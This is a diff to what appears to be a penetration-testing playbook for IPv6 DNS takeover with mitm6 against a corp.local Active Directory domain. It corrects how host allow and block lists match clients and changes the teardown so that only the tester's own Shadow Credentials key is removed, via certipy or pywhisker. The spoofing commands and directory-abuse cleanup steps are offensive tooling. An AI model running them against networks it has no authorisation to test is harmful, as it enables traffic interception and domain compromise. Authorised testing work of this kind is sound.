@@ -39,9 +39,10 @@ Decision from recon:
 sudo mitm6 -d corp.local
 # Add interface + surgical allow/deny lists
 sudo mitm6 -i eth0 -d corp.local --ignore-nofqdn
-sudo mitm6 -i eth0 -d corp.local -hw TARGETHOST -hb OTHERHOST   # host allow / host-blacklist
-# Only answer a specific client (MAC) — surgical, lowest footprint
-sudo mitm6 -i eth0 -d corp.local --host-allowlist <client_mac>
+sudo mitm6 -i eth0 -d corp.local -hw ws01.corp.local -hb ws02.corp.local   # host allowlist / blocklist (FQDN)
+# Only answer one client — surgical, lowest footprint. --host-allowlist (-hw) matches the FQDN the
+#   client sends in its DHCPv6 request, not a MAC; add --ignore-nofqdn to skip clients that send none
+sudo mitm6 -i eth0 -d corp.local --host-allowlist ws01.corp.local --ignore-nofqdn
 # Relay DNS for multiple domains / match the DNS suffix handed to clients
 sudo mitm6 -i eth0 -d corp.local -d dev.corp.local
 ```
@@ -132,8 +133,11 @@ sudo atk6-flood_dhcpc6 eth0
 # 3. REVERT every directory write you made:
 #    RBCD:    clear msDS-AllowedToActOnBehalfOfOtherIdentity on the target computer
 bloodyAD -u user -p pass -d corp.local --host DC_IP remove rbcd TARGET$ ATTACKER$
-#    Shadow Credentials: remove the msDS-KeyCredentialLink you added
-certipy shadow clear -u user@corp.local -p pass -account 'victim$' -dc-ip DC_IP
+#    Shadow Credentials: remove ONLY the key you added, by its DeviceID (logged when added, or
+#    shown by `certipy shadow list`). `shadow clear` wipes every msDS-KeyCredentialLink value,
+#    including legitimate Windows Hello for Business / device keys -- never use it in teardown.
+certipy shadow remove -u user@corp.local -p pass -account 'victim$' -device-id <DEVICE_ID> -dc-ip DC_IP
+#    or: pywhisker -d corp.local -u user -p pass --target 'victim$' --action remove --device-id <DEVICE_ID>
 #    ESC8 cert: revoke the issued certificate at the CA
 # 4. Log every artifact (attribute, object, cert serial, ccache) in the cleanup record.
 ```
